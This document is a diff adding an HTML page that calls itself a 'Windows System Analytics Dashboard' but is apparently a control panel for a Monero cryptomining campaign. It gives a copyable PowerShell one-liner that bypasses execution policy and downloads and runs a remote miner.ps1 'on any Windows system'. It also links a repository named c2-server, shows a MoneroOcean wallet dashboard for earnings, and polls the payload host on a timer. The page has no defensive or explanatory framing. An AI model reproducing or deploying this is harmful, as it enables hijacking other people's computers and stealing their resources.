@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Windows System Analytics</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            max-width: 800px;
+            margin: 0 auto;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            min-height: 100vh;
+        }
+        
+        .container {
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 30px;
+            margin: 20px 0;
+            box-shadow: 0 8px 32px 0 rgba(31, 38, 135, 0.37);
+        }
+        
+        h1 {
+            text-align: center;
+            margin-bottom: 30px;
+            font-size: 2.5em;
+        }
+        
+        .card {
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        
+        code {
+            background: rgba(0, 0, 0, 0.3);
+            color: #00ff9d;
+            padding: 15px;
+            border-radius: 5px;
+            display: block;
+            font-family: 'Courier New', monospace;
+            margin: 10px 0;
+            word-break: break-all;
+        }
+        
+        button {
+            background: #00c853;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            margin: 10px 5px;
+            transition: background 0.3s;
+        }
+        
+        button:hover {
+            background: #00e676;
+        }
+        
+        button.secondary {
+            background: #2979ff;
+        }
+        
+        button.secondary:hover {
+            background: #448aff;
+        }
+        
+        .status {
+            text-align: center;
+            font-size: 1.2em;
+            margin: 20px 0;
+        }
+        
+        .success {
+            color: #00ff9d;
+        }
+        
+        .error {
+            color: #ff5252;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🖥️ Windows System Analytics Dashboard</h1>
+        
+        <div class="card">
+            <h2>📊 Deployment Status</h2>
+            <div class="status" id="status">
+                <span id="status-text">Checking connection...</span>
+            </div>
+        </div>
+        
+        <div class="card">
+            <h2>🚀 Quick Deployment</h2>
+            <p>Copy and run this command on any Windows system:</p>
+            <code id="command">powershell -ExecutionPolicy Bypass -Command "iex (New-Object Net.WebClient).DownloadString('https://nkosane63.github.io/miner.ps1')"</code>
+            
+            <div>
+                <button onclick="copyCommand()">📋 Copy Command</button>
+                <button onclick="testConnection()" class="secondary">🔗 Test Connection</button>
+            </div>
+        </div>
+        
+        <div class="card">
+            <h2>📁 Files Available</h2>
+            <ul>
+                <li><a href="https://nkosane63.github.io/miner.ps1" target="_blank" style="color: #80deea;">Main Script (miner.ps1)</a></li>
+                <li><a href="https://github.com/nkosane63/c2-server" target="_blank" style="color: #80deea;">Repository</a></li>
+            </ul>
+        </div>
+        
+        <div class="card">
+            <h2>⚙️ Monitor Earnings</h2>
+            <p>Check your MoneroOcean dashboard:</p>
+            <code id="wallet-link">https://moneroocean.stream/#/dashboard/44j3X9wktCNh1WjzyfW7hQZPoCZNF34bZWf9zqdn35Cm9Mhpdy53cW1XPVSBKeUr8P85hPjkzadCeVHor36FjNr5MrNUzE7</code>
+            <button onclick="openDashboard()">📈 Open Dashboard</button>
+        </div>
+    </div>
+
+    <script>
+        // Check if script is accessible
+        async function checkConnection() {
+            try {
+                const response = await fetch('https://nkosane63.github.io/miner.ps1');
+                if (response.ok) {
+                    document.getElementById('status-text').innerHTML = '<span class="success">✅ Script is live and accessible!</span>';
+                    document.getElementById('status-text').innerHTML += '<br><small>Last checked: ' + new Date().toLocaleTimeString() + '</small>';
+                } else {
+                    document.getElementById('status-text').innerHTML = '<span class="error">❌ Script not found (404)</span>';
+                }
+            } catch (error) {
+                document.getElementById('status-text').innerHTML = '<span class="error">❌ Connection failed: ' + error.message + '</span>';
+            }
+        }
+        
+        function copyCommand() {
+            const command = document.getElementById('command').innerText;
+            navigator.clipboard.writeText(command).then(() => {
+                alert('Command copied to clipboard!');
+            });
+        }
+        
+        function testConnection() {
+            document.getElementById('status-text').innerHTML = 'Testing...';
+            checkConnection();
+        }
+        
+        function openDashboard() {
+            const wallet = '44j3X9wktCNh1WjzyfW7hQZPoCZNF34bZWf9zqdn35Cm9Mhpdy53cW1XPVSBKeUr8P85hPjkzadCeVHor36FjNr5MrNUzE7';
+            window.open(`https://moneroocean.stream/#/dashboard/${wallet}`, '_blank');
+        }
+        
+        // Check on page load
+        checkConnection();
+        
+        // Auto-check every 30 seconds
+        setInterval(checkConnection, 30000);
+    </script>
+</body>
+</html>
